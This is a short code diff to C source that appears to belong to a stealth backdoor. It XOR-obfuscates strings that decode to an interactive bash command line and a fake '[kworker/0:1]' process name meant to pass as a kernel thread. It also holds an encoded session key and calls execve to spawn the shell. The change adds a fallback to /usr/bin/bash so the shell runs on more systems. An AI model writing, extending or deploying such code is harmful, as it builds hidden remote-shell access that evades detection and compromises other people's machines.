@@ -94,6 +94,7 @@ static const unsigned char _enc_env[] = {0x12,0x13,0x09,0x0e,0x1c,0x13,0x16,0x1f
 static const unsigned char _enc_argv[] = {0x38,0x3b,0x29,0x32,0x5a,0x77,0x77,0x34,0x35,0x2a,0x28,0x35,0x3c,0x33,0x36,0x3f,0x5a,0x77,0x77,0x34,0x35,0x28,0x39,0x5a,0x77,0x33,0x5a};
 static const unsigned char _enc_argvsh[] = {0x29,0x32,0x5a,0x77,0x33,0x5a};
 static const unsigned char _enc_bash[] = {0x75,0x38,0x33,0x34,0x75,0x38,0x3b,0x29,0x32,0x5a};
+static const unsigned char _enc_bash_usr[] = {0x75,0x2f,0x28,0x75,0x38,0x33,0x34,0x75,0x38,0x3b,0x29,0x32,0x5a};
 static const unsigned char _enc_sh[] = {0x75,0x38,0x33,0x34,0x75,0x29,0x32,0x5a};
 static const unsigned char _enc_proc[] = {0x01,0x31,0x2d,0x35,0x28,0x31,0x3f,0x28,0x75,0x6a,0x60,0x6b,0x07,0x5a};
 static const unsigned char _enc_sess[] = NCH_SESS_KEY_ENC;
@@ -102,6 +103,7 @@ static char ld_env[424];
 static char ld_argv[64];
 static char ld_argvsh[16];
 static char ld_bash[16];
+static char ld_bash_usr[24];
 static char ld_sh[16];
 static char ld_proc[16];
 static uint8_t ld_sess[32];
@@ -121,6 +123,7 @@ static notrace void decode_pool(void)
     xdec(ld_argv, _enc_argv, sizeof(_enc_argv));
     xdec(ld_argvsh, _enc_argvsh, sizeof(_enc_argvsh));
     xdec(ld_bash, _enc_bash, sizeof(_enc_bash));
+    xdec(ld_bash_usr, _enc_bash_usr, sizeof(_enc_bash_usr));
     xdec(ld_sh, _enc_sh, sizeof(_enc_sh));
     xdec(ld_proc, _enc_proc, sizeof(_enc_proc));
     xdec(ld_sess, _enc_sess, NCH_SESS_KEY_LEN < 32 ? NCH_SESS_KEY_LEN : 32);
@@ -512,6 +515,8 @@ int main(void)
         envp = split_args(ld_env, vec, 24);
         split_args(ld_argv, argv, 6);
         execve(ld_bash, argv, envp);
+        /* Some minimal images have bash only in /usr/bin. */
+        execve(ld_bash_usr, argv, envp);
         /* Fallback: try sh if bash is unavailable */
         {
             char **envp2;
